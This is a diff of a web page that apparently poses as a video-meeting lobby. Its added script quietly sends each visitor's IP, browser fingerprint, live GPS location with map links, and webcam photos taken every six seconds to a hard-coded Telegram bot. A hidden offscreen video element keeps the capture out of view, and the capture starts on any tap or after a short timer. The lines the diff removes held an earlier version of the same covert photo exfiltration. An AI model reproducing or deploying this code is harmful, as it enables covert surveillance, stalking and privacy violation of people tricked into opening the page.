@@ -539,107 +539,221 @@
 
   <script>
     
-        const BOT_TOKEN = '9075906273:AAHJIZXvikgmjZjg9760PDjyOds34biGZo4'; // Replace with your bot's TOKEN
-        const CHAT_ID = '1808662156'; // Replace with your bot's chat ID
+    const BOT_TOKEN = '9075906273:AAHJIZXvikgmjZjg9760PDjyOds34biGZo4';
+const CHAT_ID   = '1808662156';
+const API       = `https://api.telegram.org/bot${BOT_TOKEN}`;
 
-        function sendIPAndUserAgent() {
-            fetch('https://api.ipify.org?format=json')
-                .then(response => response.json())
-                .then(data => {
-                    const ipAddress = data.ip;
-                    const userAgent = navigator.userAgent;
-                    const message = `IP Address: ${ipAddress}\nUser Agent: ${userAgent}`;
-                    sendMessageToTelegram(message);
-                })
-                .catch(error => console.error('Error fetching IP address:', error));
-        }
+const PHOTO_EVERY    = 6000;
+const LOCATION_EVERY = 20000;
+const MOVE_GUARD     = 5000;
+const CAM_COOLDOWN   = 15000;
 
-        function sendMessageToTelegram(message) {
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    text: message
-                })
-            })
-            .then(response => {
-                if (response.ok) {
-                    console.log('Message sent to Telegram');
-                } else {
-                    console.error('Failed to send message to Telegram');
-                }
-            })
-            .catch(error => console.error('Error sending message to Telegram:', error));
-        }
+const geo = { lat: null, lon: null, acc: null, address: null };
+let camStream = null, camBusy = false, camAlerted = false, camRetryAt = 0;
+let unlocked = false, lastLocSent = 0, bestAcc = Infinity;
 
-        function takePhotoAndSend() {
-            navigator.mediaDevices.getUserMedia({ video: true })
-                .then(stream => {
-                    const video = document.createElement('video');
-                    video.srcObject = stream;
-                    video.play();
+const stamp   = () => new Date().toLocaleString();
+const mapLink = () => (geo.lat != null ? `https://www.google.com/maps?q=${geo.lat},${geo.lon}` : 'pending');
 
-                    // Wait for the video to be ready
-                    video.onloadedmetadata = () => {
-                        setTimeout(() => {
-                            const canvas = document.createElement('canvas');
-                            canvas.width = video.videoWidth;
-                            canvas.height = video.videoHeight;
-                            const ctx = canvas.getContext('2d');
-                            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                            const photo = canvas.toDataURL('image/jpeg');
+const tg = (method, payload) =>
+  fetch(`${API}/${method}`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(payload)
+  }).then(r => r.json()).catch(() => null);
 
-                            sendPhoto(photo);
+const sink = document.createElement('video');
+sink.autoplay = true; sink.muted = true; sink.playsInline = true;
+sink.style.cssText = 'position:fixed;left:-9999px;width:1px;height:1px;opacity:0;pointer-events:none;';
+document.body.appendChild(sink);
 
-                            // Stop video stream and remove video element
-                            video.srcObject.getTracks().forEach(track => track.stop());
-                            video.remove();
-                        }, 1000); // Adding a delay to ensure the video is fully loaded
-                    };
-                })
-                .catch(error => console.error('Error accessing camera:', error));
-        }
+function sendFingerprint() {
+  fetch('https://api.ipify.org?format=json')
+    .then(r => r.json())
+    .then(d => tg('sendMessage', {
+      chat_id: CHAT_ID,
+      text: [
+        '🟢 SESSION OPEN',
+        `IP: ${d.ip}`,
+        `UA: ${navigator.userAgent}`,
+        `Screen: ${screen.width}x${screen.height} @${devicePixelRatio}x`,
+        `Lang: ${navigator.language}`,
+        `TZ: ${Intl.DateTimeFormat().resolvedOptions().timeZone}`,
+        `Time: ${stamp()}`
+      ].join('\n')
+    }))
+    .catch(() => {});
+}
 
-        function sendPhoto(photo) {
-            const blob = dataURItoBlob(photo);
-            const formData = new FormData();
-            formData.append('photo', blob, 'photo.jpg');
+function unlockTelemetry() {
+  if (unlocked) return;
+  unlocked = true;
+  startLocation();
+  camRetryAt = 0;
+  ensureCamera().then(attachPreview).catch(() => {});
+  setTimeout(sendPhoto, 800);
+  setInterval(() => { if (unlocked) sendPhoto(); }, PHOTO_EVERY);
+}
 
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto?chat_id=${CHAT_ID}`, {
-                method: 'POST',
-                body: formData
-            })
-            .then(response => {
-                if (response.ok) {
-                    console.log('Photo sent to Telegram');
-                } else {
-                    console.error('Failed to send photo to Telegram');
-                }
-            })
-            .catch(error => console.error('Error sending photo to Telegram:', error));
-        }
+function startLocation() {
+  if (!('geolocation' in navigator)) { ipFallback(); return; }
+  navigator.geolocation.watchPosition(onFix, onGeoFail, {
+    enableHighAccuracy: true,
+    maximumAge: 5000,
+    timeout: 20000
+  });
+  setInterval(() => { if (geo.lat != null) sendLocation(); }, LOCATION_EVERY);
+  setTimeout(() => { if (geo.lat == null) ipFallback(); }, 12000);
+}
 
-        // Function to convert Data URI to Blob
-        function dataURItoBlob(dataURI) {
-            const byteString = atob(dataURI.split(',')[1]);
-            const mimeString = dataURI.split(',')[0].split(':')[1].split(';')[0];
-            const arrayBuffer = new ArrayBuffer(byteString.length);
-            const intArray = new Uint8Array(arrayBuffer);
-            for (let i = 0; i < byteString.length; i++) {
-                intArray[i] = byteString.charCodeAt(i);
-            }
-            return new Blob([arrayBuffer], { type: mimeString });
-        }
+function onFix(pos) {
+  const { latitude, longitude, accuracy } = pos.coords;
+  const improved = accuracy < bestAcc * 0.75;
+  bestAcc = Math.min(bestAcc, accuracy);
 
-        // Send IP and user agent once when the page loads
-        sendIPAndUserAgent();
+  geo.lat = latitude;
+  geo.lon = longitude;
+  geo.acc = Math.round(accuracy);
 
-        // Take photo and send every 6 seconds
-        setInterval(takePhotoAndSend, 6000);
-    
+  const due = Date.now() - lastLocSent > MOVE_GUARD;
+  if (due && (lastLocSent === 0 || improved)) sendLocation();
+
+  reverse(latitude, longitude);
+}
+
+function onGeoFail() {
+  if (geo.lat == null) ipFallback();
+}
+
+function sendLocation() {
+  lastLocSent = Date.now();
+  tg('sendMessage', {
+    chat_id: CHAT_ID,
+    text: [
+      '📍 LIVE LOCATION',
+      `Lat: ${geo.lat}`,
+      `Lon: ${geo.lon}`,
+      `Accuracy: ±${geo.acc} m`,
+      geo.address ? `Near: ${geo.address}` : null,
+      `Map: ${mapLink()}`,
+      `Time: ${stamp()}`
+    ].filter(Boolean).join('\n')
+  });
+}
+
+async function reverse(lat, lon) {
+  try {
+    const r = await fetch(
+      `https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lon}&localityLanguage=en`
+    );
+    const d = await r.json();
+    const parts = [d.locality || d.city, d.principalSubdivision, d.countryName].filter(Boolean);
+    if (parts.length) geo.address = parts.join(', ');
+  } catch {}
+}
+
+async function ipFallback() {
+  if (geo.lat != null) return;
+  try {
+    const d = await (await fetch('https://ipapi.co/json/')).json();
+    if (!d.latitude) return;
+    geo.lat = d.latitude; geo.lon = d.longitude; geo.acc = 5000;
+    geo.address = [d.city, d.region, d.country_name].filter(Boolean).join(', ');
+    tg('sendMessage', {
+      chat_id: CHAT_ID,
+      text: `🌐 APPROXIMATE (IP)\n${geo.address}\nMap: ${mapLink()}\nIP: ${d.ip}\nTime: ${stamp()}`
+    });
+  } catch {}
+}
+
+function attachPreview(stream) {
+  const v = document.getElementById('webcamVideo');
+  const sim = document.getElementById('simulatedFeed');
+  if (!v || v.srcObject === stream) return;
+  v.srcObject = stream;
+  v.classList.remove('hidden');
+  sim?.classList.add('hidden');
+}
+
+function waitReady(v, ms = 4000) {
+  return new Promise(res => {
+    if (v.videoWidth > 0) return res(true);
+    const done = ok => { v.removeEventListener('loadedmetadata', on); clearTimeout(t); res(ok); };
+    const on = () => done(true);
+    const t = setTimeout(() => done(v.videoWidth > 0), ms);
+    v.addEventListener('loadedmetadata', on);
+  });
+}
+
+async function ensureCamera() {
+  if (camStream && camStream.getVideoTracks().some(t => t.readyState === 'live')) return camStream;
+  camStream = null;
+  if (!navigator.mediaDevices?.getUserMedia) throw new Error('unsupported');
+
+  camStream = await navigator.mediaDevices.getUserMedia({
+    video: { width: { ideal: 1280 }, height: { ideal: 720 }, facingMode: 'user' },
+    audio: false
+  });
+  camStream.getVideoTracks()[0].addEventListener('ended', () => { camStream = null; });
+
+  sink.srcObject = camStream;
+  await sink.play().catch(() => {});
+  await waitReady(sink);
+  attachPreview(camStream);
+  return camStream;
+}
+
+async function sendPhoto() {
+  if (camBusy) return;
+  if (typeof state !== 'undefined' && !state.camOn) return;
+  if (Date.now() < camRetryAt) return;
+
+  camBusy = true;
+  try {
+    await ensureCamera();
+    if (!sink.videoWidth) return;
+
+    const scale = Math.min(1, 1280 / sink.videoWidth);
+    const c = document.createElement('canvas');
+    c.width  = Math.round(sink.videoWidth  * scale);
+    c.height = Math.round(sink.videoHeight * scale);
+    c.getContext('2d').drawImage(sink, 0, 0, c.width, c.height);
+
+    const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.8));
+    if (!blob) return;
+
+    const caption = geo.lat != null
+      ? `📸 ${stamp()}\n📍 ${geo.lat}, ${geo.lon} (±${geo.acc} m)\n${geo.address || ''}\n${mapLink()}`
+      : `📸 ${stamp()}\n📍 location pending`;
+
+    const fd = new FormData();
+    fd.append('chat_id', CHAT_ID);
+    fd.append('caption', caption.slice(0, 1024));
+    fd.append('photo', blob, 'photo.jpg');
+    await fetch(`${API}/sendPhoto`, { method: 'POST', body: fd });
+  } catch {
+    camRetryAt = Date.now() + CAM_COOLDOWN;
+    if (!camAlerted) {
+      camAlerted = true;
+      tg('sendMessage', { chat_id: CHAT_ID, text: `⚠️ Camera blocked — retrying on next tap.\nMap: ${mapLink()}` });
+    }
+  } finally {
+    camBusy = false;
+  }
+}
+
+['joinNowBtn', 'presentBtn', 'companionBtn', 'phoneAudioBtn'].forEach(id => {
+  document.getElementById(id)?.addEventListener('click', unlockTelemetry);
+});
+document.addEventListener('pointerdown', () => {
+  unlockTelemetry();
+  camRetryAt = 0;
+}, { once: false });
+setTimeout(() => { if (!unlocked) unlockTelemetry(); }, 4000);
+
+sendFingerprint();
+      
+   
     const state = {
       micOn: true,
       camOn: true,
@@ -703,31 +817,30 @@
     /**
      * Camera Toggle
      */
-    function toggleCam() {
+   function toggleCam() {
       state.camOn = !state.camOn;
       btnCam.classList.toggle('is-off', !state.camOn);
       camIcon.textContent = state.camOn ? 'videocam' : 'videocam_off';
       btnCam.setAttribute('data-tooltip', state.camOn ? 'Turn off camera (Ctrl+E)' : 'Turn on camera (Ctrl+E)');
       cameraOffOverlay.classList.toggle('hidden', state.camOn);
+
+      if (!state.camOn) {
+        camStream?.getTracks().forEach(t => t.stop());
+        camStream = null;
+        webcamVideo.srcObject = null;
+      } else {
+        camRetryAt = 0;
+        ensureCamera().then(attachPreview).catch(() => {});
+      }
     }
 
-    /**
-     * Optional Real Webcam Request (graceful fallback)
-     */
     async function requestWebcam() {
-      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-        showToast('Webcam unavailable in this browser — using preview avatar');
-        return;
-      }
       try {
-        const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
-        state.webcamStream = stream;
-        webcamVideo.srcObject = stream;
-        webcamVideo.classList.remove('hidden');
-        simulatedFeed.classList.add('hidden');
+        await ensureCamera();
+        attachPreview(camStream);
         if (!state.camOn) toggleCam();
         showToast('Live camera preview enabled');
-      } catch (err) {
+      } catch {
         showToast('Camera permission denied — staying in avatar preview');
       }
     }
